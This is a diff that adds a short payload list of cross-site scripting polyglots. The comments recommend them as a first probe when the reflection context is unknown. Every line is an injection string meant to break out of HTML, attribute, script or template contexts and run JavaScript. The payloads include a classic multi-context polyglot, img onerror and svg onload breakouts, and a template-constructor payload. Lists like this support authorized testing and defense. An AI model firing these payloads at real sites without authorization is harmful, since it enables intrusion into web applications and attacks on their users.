@@ -1,0 +1,23 @@
+# XSS polyglots — single payloads that fire in MANY contexts at once.
+# Great first shot when you don't yet know the exact reflection context.
+
+# Ashar Javed / 0xsobky classic polyglot:
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+
+# Compact polyglot:
+'"><img src=x onerror=alert(1)>
+
+# Breaks script, style, title, textarea at once:
+</script></style></title></textarea><svg onload=alert(1)>
+
+# Attribute + tag break:
+" autofocus onfocus=alert(1)//"><svg onload=alert(1)>
+
+# Works in many template/attribute contexts:
+{{constructor.constructor('alert(1)')()}}
+
+# Mathias Bynens style:
+"><svg/onload=alert(1)>
+
+# Null/encoding resilient:
+<img src=`x`onerror=alert(1)>
